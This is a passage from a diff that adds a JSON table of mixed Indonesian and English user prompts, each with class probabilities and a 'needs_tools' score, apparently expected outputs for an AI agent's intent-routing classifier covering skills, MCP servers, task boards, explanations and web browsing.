+      0.98,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.4
+  },
+  "load playbook review UI": {
+    "probs": [
+      0.0,
+      0.17,
+      0.0,
+      0.04,
+      0.0,
+      0.74,
+      0.01,
+      0.0,
+      0.01,
+      0.03
+    ],
+    "needs_tools": 0.35
+  },
+  "panggil skill deploy-checklist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.97,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.59
+  },
+  "panggil skill git-commit-guide": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.97,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.26
+  },
+  "panggil playbook review UI": {
+    "probs": [
+      0.03,
+      0.09,
+      0.01,
+      0.33,
+      0.0,
+      0.36,
+      0.07,
+      0.0,
+      0.02,
+      0.09
+    ],
+    "needs_tools": 0.6
+  },
+  "daftarkan skill deploy-checklist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.41
+  },
+  "daftarkan skill git-commit-guide": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.33
+  },
+  "daftarkan playbook review UI": {
+    "probs": [
+      0.0,
+      0.01,
+      0.77,
+      0.04,
+      0.04,
+      0.03,
+      0.04,
+      0.0,
+      0.01,
+      0.06
+    ],
+    "needs_tools": 0.67
+  },
+  "pakai MCP postgres": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.55
+  },
+  "pakai MCP github": {
+    "probs": [
+      0.01,
+      0.0,
+      0.0,
+      0.01,
+      0.11,
+      0.0,
+      0.0,
+      0.0,
+      0.85,
+      0.02
+    ],
+    "needs_tools": 0.64
+  },
+  "pakai MCP filesystem": {
+    "probs": [
+      0.02,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.96,
+      0.01
+    ],
+    "needs_tools": 0.66
+  },
+  "call MCP postgres": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.68
+  },
+  "call MCP github": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.12,
+      0.01,
+      0.0,
+      0.0,
+      0.86,
+      0.01
+    ],
+    "needs_tools": 0.56
+  },
+  "call MCP filesystem": {
+    "probs": [
+      0.02,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.97,
+      0.0
+    ],
+    "needs_tools": 0.68
+  },
+  "query via MCP postgres": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.63
+  },
+  "query via MCP github": {
+    "probs": [
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.31,
+      0.01,
+      0.0,
+      0.0,
+      0.66,
+      0.01
+    ],
+    "needs_tools": 0.74
+  },
+  "query via MCP filesystem": {
+    "probs": [
+      0.06,
+      0.05,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.89,
+      0.0
+    ],
+    "needs_tools": 0.78
+  },
+  "buat task board refactor engine": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.78
+  },
+  "buat task backlog release": {
+    "probs": [
+      0.0,
+      0.0,
+      0.27,
+      0.26,
+      0.1,
+      0.0,
+      0.23,
+      0.0,
+      0.02,
+      0.12
+    ],
+    "needs_tools": 0.5
+  },
+  "buat task kolom in progress": {
+    "probs": [
+      0.0,
+      0.0,
+      0.53,
+      0.02,
+      0.01,
+      0.0,
+      0.3,
+      0.0,
+      0.05,
+      0.09
+    ],
+    "needs_tools": 0.6
+  },
+  "lihat task board refactor engine": {
+    "probs": [
+      0.18,
+      0.12,
+      0.69,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.8
+  },
+  "lihat task backlog release": {
+    "probs": [
+      0.03,
+      0.52,
+      0.0,
+      0.06,
+      0.18,
+      0.03,
+      0.04,
+      0.0,
+      0.08,
+      0.06
+    ],
+    "needs_tools": 0.54
+  },
+  "lihat task kolom in progress": {
+    "probs": [
+      0.02,
+      0.58,
+      0.0,
+      0.01,
+      0.01,
+      0.01,
+      0.2,
+      0.0,
+      0.08,
+      0.09
+    ],
+    "needs_tools": 0.49
+  },
+  "update task board refactor engine": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "update task backlog release": {
+    "probs": [
+      0.0,
+      0.0,
+      0.74,
+      0.06,
+      0.08,
+      0.0,
+      0.06,
+      0.0,
+      0.02,
+      0.04
+    ],
+    "needs_tools": 0.67
+  },
+  "update task kolom in progress": {
+    "probs": [
+      0.0,
+      0.0,
+      0.81,
+      0.0,
+      0.01,
+      0.0,
+      0.11,
+      0.0,
+      0.04,
+      0.03
+    ],
+    "needs_tools": 0.6
+  },
+  "pindahkan task board refactor engine": {
+    "probs": [
+      0.01,
+      0.0,
+      0.7,
+      0.06,
+      0.04,
+      0.01,
+      0.11,
+      0.0,
+      0.02,
+      0.05
+    ],
+    "needs_tools": 0.79
+  },
+  "pindahkan task backlog release": {
+    "probs": [
+      0.0,
+      0.0,
+      0.52,
+      0.04,
+      0.17,
+      0.0,
+      0.09,
+      0.0,
+      0.03,
+      0.15
+    ],
+    "needs_tools": 0.52
+  },
+  "pindahkan task kolom in progress": {
+    "probs": [
+      0.0,
+      0.0,
+      0.37,
+      0.01,
+      0.01,
+      0.0,
+      0.42,
+      0.0,
+      0.05,
+      0.14
+    ],
+    "needs_tools": 0.46
+  },
+  "jelaskan knowledge distillation": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "jelaskan garbage collector go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "jelaskan temperature scaling": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.07
+  },
+  "explain knowledge distillation": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "explain garbage collector go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "explain temperature scaling": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "apa itu garbage collector go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "apa itu temperature scaling": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "gimana cara kerja knowledge distillation": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "gimana cara kerja garbage collector go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.07
+  },
+  "gimana cara kerja temperature scaling": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.07
+  },
+  "why is quantum computing fundamentally different from classical computing": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.03
+  },
+  "what is the difference between tcp and udp": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "how does a transformer attention mechanism work conceptually": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "kenapa racing condition bisa terjadi di concurrent code": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "jelaskan konsep dependency injection dengan bahasa sederhana": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "bagaimana pendapatmu tentang monorepo vs polyrepo": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "what are your thoughts on using generics in go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "apa itu deadlock dan bagaimana cara mencegahnya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "gimana cara kerja garbage collection secara general": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "kenapa salah satu pilihan arsitektur event-driven": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.07
+  },
+  "halo, selamat pagi": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.03
+  },
+  "hello there": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.03
+  },
+  "thanks, that helped a lot": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "sip, mantap": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "boleh minta tolong jelaskan ulang": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "search the web for the latest go release notes": {
+    "probs": [
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.18
+  },
+  "cari di internet benchmark terbaru model embedding": {
+    "probs": [
+      0.07,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.93,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.2
+  },
+  "browse the product page and extract the pricing table": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.25
+  },
+  "buka website dokumentasi resmi dan rangkum quickstart-nya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.4
+  },
+  "fetch this url and save the response body": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.15
+  },
+  "isi form login di halaman web itu lalu submit": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.38
+  },
+  "cek halaman status api provider sekarang": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.27
+  },
+  "navigate to the github releases page and list latest versions": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.22
+  },
+  "ambil data cuaca dari api publik ini": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.38
+  },
+  "read the online docs about context cancellation": {
+    "probs": [
+      0.01,
+      0.12,
+      0.0,
+      0.0,
+      0.0,
+      0.86,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.44
+  },
+  "google cara setting reverse proxy nginx": {
+    "probs": [
+      0.32,
+      0.01,
+      0.15,
+      0.04,
+      0.0,
+      0.16,
+      0.0,
+      0.0,
+      0.0,
+      0.32
+    ],
+    "needs_tools": 0.2
+  },
+  "download the latest binary from the release url": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.25
   }
 }
